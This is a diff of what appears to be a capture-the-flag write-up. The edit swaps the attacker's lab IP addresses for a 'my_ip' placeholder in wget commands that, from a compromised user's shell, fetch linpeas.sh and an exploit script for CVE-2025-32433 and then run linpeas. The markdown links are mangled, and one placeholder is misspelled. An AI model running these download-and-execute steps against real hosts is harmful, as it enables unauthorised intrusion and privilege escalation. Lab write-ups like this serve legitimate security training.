@@ -59,10 +59,10 @@ python3 -m http.server 8000
 ### from ben shell
 
 ```bash
-wget [http://10.10.14.17:8000/linpeas.sh
+wget [http://my_ip:8000/linpeas.sh
 |
 |
-|](http://10.10.14.17:8000/linpeas.sh)
+|](http://mu_ip:8000/linpeas.sh)
 [linpeas.sh](http://linpeas.sh/)          100%[===================>] 828.43K   463KB/s    in 1.8s
 chmod +x [linpeas.sh](http://linpeas.sh/)
 ./linpeas.sh
@@ -120,10 +120,10 @@ sudo git clone https://github.com/omer-efe-curkus/CVE-2025-32433-Erlang-OTP-SSH-
 ### from ben shell
 
 ```bash
-wget [http://10.10.14.22:8000/cve-2025-32433.py
+wget [http://my_ip:8000/cve-2025-32433.py
 |
 |
-|](http://10.10.14.22:8000/cve-2025-32433.py)
+|](http://my_ip:8000/cve-2025-32433.py)
 [cve-2025-32433.py](http://cve-2025-32433.py/)          100%[=======================================>]   7.98K  --.-KB/s    in 0.002s
 ```
 
@@ -233,10 +233,10 @@ python3 -m http.server 8000
 ### from ben shell
 
 ```bash
-wget [http://10.10.14.17:8000/linpeas.sh
+wget [http://my_ip:8000/linpeas.sh
 |
 |
-|(http://10.10.14.17:8000/linpeas.sh)
+|(http://my_ip:8000/linpeas.sh)
 [linpeas.sh](http://linpeas.sh/)          100%[===================>] 828.43K   463KB/s    in 1.8s
 chmod +x [linpeas.sh](http://linpeas.sh/)
 ./linpeas.sh
@@ -314,10 +314,10 @@ search for this vulnerability
 ### from ben shell
 
 ```bash
-wget [http://10.10.14.22:8000/cve-2025-32433.py
+wget [http://my_ip:8000/cve-2025-32433.py
 |
 |
-|(http://10.10.14.22:8000/cve-2025-32433.py)
+|(http://my_ip:8000/cve-2025-32433.py)
 [cve-2025-32433.py](http://cve-2025-32433.py/)          100%[=======================================>]   7.98K  --.-KB/s    in 0.002s
 ```
 
